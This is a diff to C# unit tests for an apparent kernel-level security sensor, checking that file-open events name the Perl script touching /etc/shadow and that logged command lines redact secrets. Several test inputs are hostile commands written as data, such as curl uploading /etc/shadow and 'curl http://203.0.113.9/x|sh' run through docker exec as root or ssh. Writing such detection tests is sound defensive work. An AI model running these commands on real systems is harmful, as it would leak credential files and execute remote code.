@@ -283,6 +283,25 @@ public sealed class KernelSensorTests : IDisposable
         Assert.Contains(All(sensor), e => e.Message.Contains("pid=211 ", StringComparison.Ordinal));
     }
 
+    /// <summary>Perl opens /etc/shadow for every account lookup of root, so the event names the script.</summary>
+    [Theory]
+    [InlineData(" script=\"/usr/sbin/adduser\"", "-wT", "/usr/sbin/adduser", "x")]
+    [InlineData(" script=\"/usr/sbin/needrestart\"", "/usr/sbin/needrestart")]
+    [InlineData("", "-e", "getpwnam('root')", "/usr/sbin/adduser")]
+    [InlineData("", "-I/tmp", "/usr/sbin/adduser")]
+    [InlineData("", "adduser")]
+    public void A_File_Opened_By_Perl_Names_The_Script(string script, params string[] args)
+    {
+        using KernelSensor sensor = Sensor();
+        Exec(sensor, 20, 41, 12, "sh", "/usr/bin/perl", ["perl", .. args]);
+        sensor.HandleFileOpen(41, "/etc/shadow");
+        Exec(sensor, 10, 42, 12, "sh", "/usr/bin/cat", "cat", "/usr/sbin/adduser");
+        sensor.HandleFileOpen(42, "/etc/shadow");
+        List<string> opens = All(sensor).Where(e => e.EventName == KernelSensor.FileOpen).Select(e => e.Message).ToList();
+        Assert.Contains($"pid=41 exe=\"/usr/bin/perl\"{script} path=\"/etc/shadow\"", opens);
+        Assert.Contains("pid=42 exe=\"/usr/bin/cat\" path=\"/etc/shadow\"", opens);
+    }
+
     /// <summary>Any account can start programs as fast as it likes, from several parents.</summary>
     [Fact]
     public void A_Flood_Of_Starts_By_Other_Programs_Hides_No_Secret_And_No_Decoy()
@@ -506,6 +525,25 @@ public sealed class KernelSensorTests : IDisposable
     [InlineData("--token \"$(cat /etc/shadow)\" http", "sh", "-c", "curl --token \"$(cat /etc/shadow)\" http://h")]
     [InlineData("-F token=</etc/shadow", "curl", "-F", "token=</etc/shadow", "https://h")]
     [InlineData("-F token=@etc/shadow", "curl", "-F", "token=@etc/shadow", "https://h")]
+    [InlineData("-Ftoken=@/etc/shadow", "curl", "-Ftoken=@/etc/shadow", "https://h")]
+    [InlineData("-F 'token=@/etc/shadow'", "sh", "-c", "curl -F 'token=@/etc/shadow' https://h")]
+    [InlineData("DB_PASSWORD=*** x", "env", "DB_PASSWORD=@Hunter2.2024", "x")]
+    [InlineData("DB_PASSWORD=*** x", "env", "DB_PASSWORD=<Hunter2~x", "x")]
+    [InlineData("DB_PASSWORD=*** x", "sh", "-c", "DB_PASSWORD=@Hunter2.a x")]
+    [InlineData("DB_PASSWORD=*** x", "env", "DB_PASSWORD=`Hunter2", "x")]
+    [InlineData("DB_PASSWORD=*** x", "env", "DB_PASSWORD=$(Hunter2", "x")]
+    [InlineData("jwt_key=***", "env", "jwt_key=Hunter2", "x")]
+    [InlineData("-W ignore -c pw=***;import os;run()", "python3", "-W", "ignore", "-c", "pw=1;import os;run()")]
+    [InlineData("-r x -e token=***;run()", "node", "-r", "x", "-e", "token=1;run()")]
+    [InlineData("-d a=1 -r $pw=***;system('id');", "php", "-d", "a=1", "-r", "$pw=1;system('id');")]
+    [InlineData("-c pw=***;run()", "pypy3", "-c", "pw=1;run()")]
+    [InlineData("eval token=***;run()", "deno", "eval", "token=1;run()")]
+    [InlineData("-passphrase ***", "node", "a.js", "-passphrase", "Hunter2")]
+    [InlineData("sh -c pw=***;curl http://203.0.113.9/x|sh", "docker", "exec", "-u", "root", "c", "sh", "-c", "pw=1;curl http://203.0.113.9/x|sh")]
+    [InlineData("python3 -c pw=***;run()", "kubectl", "exec", "p", "--", "python3", "-c", "pw=1;run()")]
+    [InlineData("h pw=***;curl http://203.0.113.9/x|sh", "ssh", "-i", "k", "h", "pw=1;curl http://203.0.113.9/x|sh")]
+    [InlineData("h mysql -p***", "ssh", "-p", "22", "h", "mysql", "-pHunter2")]
+    [InlineData("h mysql -p*** db", "ssh", "h", "mysql -pHunter2 db")]
     [InlineData("-b /etc/shadow", "curl", "-b", "/etc/shadow", "https://h")]
     [InlineData("-b *** https", "curl", "-b", "session=Hunter2", "https://h")]
     [InlineData("mysql -p***", "chroot", "/m", "mysql", "-pHunter2")]
